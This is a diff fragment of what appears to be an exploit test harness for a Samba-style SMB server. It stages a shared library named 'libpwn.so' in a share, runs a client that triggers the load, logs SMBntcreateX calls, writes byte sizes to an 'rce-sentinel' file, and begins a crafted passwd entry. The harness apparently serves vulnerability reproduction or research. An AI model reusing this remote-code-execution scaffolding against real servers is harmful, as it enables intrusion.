@@ -946,6 +946,7 @@ stat -c %s /scratch/share/libpwn.so > /scratch/sz3
 # X=c0000034) so failure-gated diagnostics never ran - unconditional now;
 # the whole sentinel publication stays within the 128-byte read cap
 # (mode 25 + client line ~35-58 + P6K 44 <= 127)
+stat -c %s /scratch/share/libpwn.so > /scratch/sz4
 /bin/p6client
 grep -c SMBntcreateX /scratch/smbd.log > /dev/console
 echo p6j-COUNT > /dev/console
@@ -955,7 +956,7 @@ printf 'P6K ' >> /scratch/rce-sentinel
 # byte sizes ride the SENTINEL instead (B=image payload, C=share copy; the
 # loader verdict itself rides the p6n console lines, run 102)
 cp /bin/libpwn.so /scratch/share/libpwn.sek
-printf 'C:%s IM:%s S2:%s S3:%s CP:%s D:%s ' "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" "$(cat /scratch/cp.im 2>/dev/null)" "$(cat /scratch/sz2 2>/dev/null)" "$(cat /scratch/sz3 2>/dev/null)" "$(cat /scratch/cp.rc 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.sek 2>/dev/null)" >> /scratch/rce-sentinel
+printf 'C:%s S3:%s S4:%s F0:see P6C D:%s ' "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" "$(cat /scratch/sz3 2>/dev/null)" "$(cat /scratch/sz4 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.sek 2>/dev/null)" >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
